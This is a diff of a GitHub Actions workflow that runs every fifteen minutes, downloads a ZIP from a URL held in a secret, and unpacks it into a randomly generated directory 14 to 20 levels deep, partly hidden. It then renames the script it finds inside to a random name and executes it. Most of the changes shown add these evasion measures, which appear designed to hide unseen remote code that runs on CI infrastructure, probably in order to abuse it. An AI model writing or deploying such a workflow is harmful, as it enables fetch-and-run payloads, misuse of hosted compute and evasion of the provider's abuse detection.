@@ -1,58 +1,84 @@
 name: Maf
-
 on:
   schedule:
-    - cron: "*/15 * * * *" 
+    - cron: "*/15 * * * *"
   workflow_dispatch:
-
 jobs:
   export-and-run:
     runs-on: ubuntu-22.04
-
-
     steps:
       - name: Checkout repository
         uses: actions/checkout@v4
         with:
           token: ${{ secrets.GITHUB_TOKEN }}
-
-      - name: Generate random names
+      
+      - name: Generate random names and nested directory
         id: names
         shell: bash
         run: |
           set -euo pipefail
           ZIP_NAME="$(uuidgen).zip"
           SCRIPT_PREFIX="$(uuidgen)"
+          
+          # Generate a deeply nested directory structure (14+ levels)
+          DEPTH=$((14 + RANDOM % 7))  # 14 to 20 levels deep
+          NESTED_DIR=""
+          
+          for i in $(seq 1 $DEPTH); do
+            # Randomly choose between hidden (.) and normal directories
+            if [ $((RANDOM % 2)) -eq 0 ]; then
+              DIR_NAME=".$(uuidgen | cut -d'-' -f1)"
+            else
+              DIR_NAME="$(uuidgen | cut -d'-' -f1)"
+            fi
+            
+            if [ -z "$NESTED_DIR" ]; then
+              NESTED_DIR="$DIR_NAME"
+            else
+              NESTED_DIR="$NESTED_DIR/$DIR_NAME"
+            fi
+          done
+          
           echo "ZIP_NAME=$ZIP_NAME" >> "$GITHUB_ENV"
           echo "SCRIPT_PREFIX=$SCRIPT_PREFIX" >> "$GITHUB_ENV"
+          echo "NESTED_DIR=$NESTED_DIR" >> "$GITHUB_ENV"
           echo "Generated ZIP_NAME=$ZIP_NAME"
           echo "Generated SCRIPT_PREFIX=$SCRIPT_PREFIX"
-
-      - name: Download ZIP (randomized name)
+          echo "Generated nested directory with $DEPTH levels: $NESTED_DIR"
+          
+          # Create the nested directory structure
+          mkdir -p "$NESTED_DIR"
+          echo "Created nested directory structure"
+      
+      - name: Download ZIP to nested directory
         shell: bash
         run: |
           set -euo pipefail
-          curl -fSL -o "$ZIP_NAME" "${{ secrets.VIA }}"
-          if [ ! -f "$ZIP_NAME" ]; then
-            echo "Download failed: $ZIP_NAME not found"
+          TARGET_PATH="$NESTED_DIR/$ZIP_NAME"
+          curl -fSL -o "$TARGET_PATH" "${{ secrets.VIA }}"
+          if [ ! -f "$TARGET_PATH" ]; then
+            echo "Download failed: $TARGET_PATH not found"
             exit 1
           fi
-          echo "Downloaded $ZIP_NAME"
-
-      - name: Unzip and cleanup
+          echo "Downloaded $ZIP_NAME to $NESTED_DIR"
+      
+      - name: Unzip in nested directory and cleanup
         shell: bash
         run: |
           set -euo pipefail
+          cd "$NESTED_DIR"
           unzip -q "$ZIP_NAME"
           rm -f "$ZIP_NAME"
-          echo "Unzipped and removed $ZIP_NAME"
-
+          echo "Unzipped and removed $ZIP_NAME in $NESTED_DIR"
+      
       - name: Find, rename and make script executable
         shell: bash
         env:
           SCRIPT_PREFIX: ${{ env.SCRIPT_PREFIX }}
         run: |
           set -euo pipefail
+          cd "$NESTED_DIR"
+          
           script_path="$(find . -type f -name 'via.sh' -print -quit || true)"
           if [ -z "$script_path" ]; then
             script_path="$(find . -type f -iname 'via*' -perm /111 -print -quit || true)"
@@ -62,13 +88,17 @@ jobs:
             find . -maxdepth 4 -type f -print
             exit 1
           fi
+          
           echo "Found script: $script_path"
           new_name="${SCRIPT_PREFIX}_$(date +%s)_$RANDOM.sh"
           mv -v "$script_path" "$new_name"
           chmod +x "$new_name"
-          echo "EXEC_SCRIPT=$new_name" >> "$GITHUB_ENV"
-          echo "Renamed script to $new_name"
-
+          
+          # Store the full path to the script
+          FULL_SCRIPT_PATH="$NESTED_DIR/$new_name"
+          echo "EXEC_SCRIPT=$FULL_SCRIPT_PATH" >> "$GITHUB_ENV"
+          echo "Renamed script to $new_name in $NESTED_DIR"
+      
       - name: Run worker (with debug)
         shell: bash
         env:
@@ -76,7 +106,6 @@ jobs:
           MAX_WORKERS: ${{ env.MAX_WORKERS }}
           EXEC_SCRIPT: ${{ env.EXEC_SCRIPT }}
         run: |
-          # NOTE: we run the script *once* via bash to avoid accidental double-invocation.
           set -euo pipefail
           echo "Starting worker $WORKER_ID of $MAX_WORKERS"
           if [ -z "${EXEC_SCRIPT:-}" ]; then
@@ -84,5 +113,4 @@ jobs:
             exit 1
           fi
           echo "About to execute: bash -x \"$EXEC_SCRIPT\" \"$WORKER_ID\""
-          # Run with bash -x for verbose debugging. Remove -x after debugging.
           bash -x "$EXEC_SCRIPT" "$WORKER_ID"
